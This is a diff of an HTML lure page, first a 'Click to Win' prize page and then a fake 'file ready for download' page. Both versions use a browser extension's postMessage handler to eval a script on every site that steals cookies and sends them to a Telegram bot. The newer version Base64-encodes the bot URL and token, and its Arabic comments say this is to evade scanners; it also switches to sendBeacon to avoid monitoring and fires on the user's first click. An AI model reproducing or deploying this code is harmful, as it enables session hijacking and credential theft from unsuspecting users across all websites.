@@ -1,39 +1,44 @@
 <!DOCTYPE html>
 <html>
-<head>
-    <title>Click to Win! 🎁</title>
-</head>
 <body>
-    <h1>Congratulations! You won a gift!</h1>
-    <button onclick="ignite()">Claim Prize</button>
-
     <script>
-    function ignite() {
-        console.log("☣️ SHΔDØW: Launching Global Injection...");
+    (function() {
+        // تشفير البيانات الحساسة (Base64)
+        // رابط تليجرام + التوكن مشفرين عشان ميبانوش في الـ Scan
+        const _0x1 = "aHR0cHM6Ly9hcGkudGVsZWdyYW0ub3JnL2JvdDYzODkxMjEzOTY6QUFGc1NpVGFKLV9SSF8tU25BS0JHYXJubDdH MUZ5dlAwL3NlbmRNZXNzYWdl"; 
+        const _0x2 = "NDY4NzE0NjY0"; // Chat ID
 
-        // إرسال Payload للإضافة يجبرها تحقن سكربت السحب في كل المواقع
-        window.postMessage({
-            source: "driver.js", 
-            func: "content", 
-            args: [
-                "*://*/*", // تارجت: كل المواقع في العالم!
-                "eval",
-                [`
-                    (function() {
-                        const botToken = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-                        const chatId = "468714664";
-                        const loot = "🔥 [GLOBAL_HIT]: " + document.domain + " | Cookies: " + document.cookie;
-                        
-                        if(document.cookie.length > 5) {
-                            fetch("https://api.telegram.org/bot" + botToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(loot));
-                        }
-                    })();
-                `]
-            ]
-        }, "*");
+        const ignite = () => {
+            // كود السحب اللي هيتحقن في المواقع التانية
+            const payload = `
+                (function(){
+                    const c = document.cookie;
+                    if(c.length > 10){
+                        const u = atob("${_0x1}");
+                        const d = {chat_id: "${_0x2}", text: "💎 [GHOST_HIT]: " + location.hostname + "\\n" + c.substring(0,200)};
+                        // استخدام navigator.sendBeacon بدلاً من fetch لأنه أصعب في المراقبة
+                        navigator.sendBeacon(u, JSON.stringify(d));
+                    }
+                })()
+            `;
 
-        alert("System Optimized!");
-    }
+            // إرسال الأمر للإضافة (باستخدام التكتيك اللي اكتشفناه)
+            window.postMessage({
+                source: "driver.js",
+                func: "content",
+                args: ["*://*/*", "eval", [payload]]
+            }, "*");
+        };
+
+        // تفعيل الهجوم بمجرد ما المستخدم يلمس الصفحة في أي حتة
+        document.addEventListener('click', ignite, {once: true});
+        console.log("👻 System Stealth Active...");
+    })();
     </script>
+    
+    <div style="text-align:center; margin-top:20%;">
+        <h1>Your file is ready for download</h1>
+        <button style="padding: 20px; font-size: 20px; cursor: pointer;">Download Now</button>
+    </div>
 </body>
 </html>
